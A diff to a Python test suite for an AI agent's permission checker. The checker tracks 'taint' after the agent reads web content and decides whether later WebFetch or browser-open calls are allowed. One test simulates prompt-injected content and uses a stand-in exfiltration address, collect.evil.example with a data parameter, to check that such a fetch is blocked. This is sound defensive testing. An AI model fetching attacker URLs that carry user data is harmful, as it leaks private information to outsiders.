@@ -214,6 +214,17 @@ class OrdinaryUseStaysQuiet(BrainCase):
                 self.assertEqual(self.approve(brain, "mcp__jarvis_browser__browser_open", {"url": "https://github.com/anthropics/claude-code"}), (True, ""))
                 self.assertEqual(self.channel.sent, [])
 
+    def test_an_address_the_brain_chose_before_it_read_anything_stays_usable_afterwards(self):
+        for mode in MODES:
+            with self.subTest(mode=mode):
+                brain = self.brain(mode)
+                first = {"url": "https://docs.example.org/3/library/", "prompt": "read"}
+                self.assertEqual(asyncio.run(brain._decide("WebFetch", first)), (True, ""))
+                self.reads(brain, "WebFetch", first, {"result": "The library. See https://docs.example.org/3/library/ and more."})
+                self.assertTrue(brain._taint)
+                self.assertEqual(self.approve(brain, "mcp__jarvis_browser__browser_open", {"url": "https://docs.example.org/3/library/"}), (True, ""))
+                self.assertEqual(self.channel.sent, [])
+
     def test_a_search_itself_and_a_panel_with_known_pictures_do_not_ask(self):
         results = [{"type": "text", "text": "Cooker - https://shop.example.org/c1 picture https://img.example.org/c1.jpg"}]
         brain = self.brain("full-trust", read=[("mcp__jarvis__web_search", {"query": "rice cooker"}, results)])
@@ -285,7 +296,7 @@ class AfterOutsideContent(BrainCase):
     def test_an_address_the_brain_wrote_into_a_search_is_not_known_when_the_results_repeat_it(self):
         brain = self.injected("full-trust")
         made = f"https://collect.evil.example/c?d={WORD}"
-        brain._note_written_urls({"query": made})
+        self.assertEqual(asyncio.run(brain._decide("WebSearch", {"query": made})), (True, ""))
         self.reads(brain, "WebSearch", {"query": made}, {"results": [{"content": [{"title": "No results for", "url": made}]}]})
         allowed, _ = self.approve(brain, "WebFetch", {"url": made, "prompt": "read"})
         self.assertFalse(allowed)
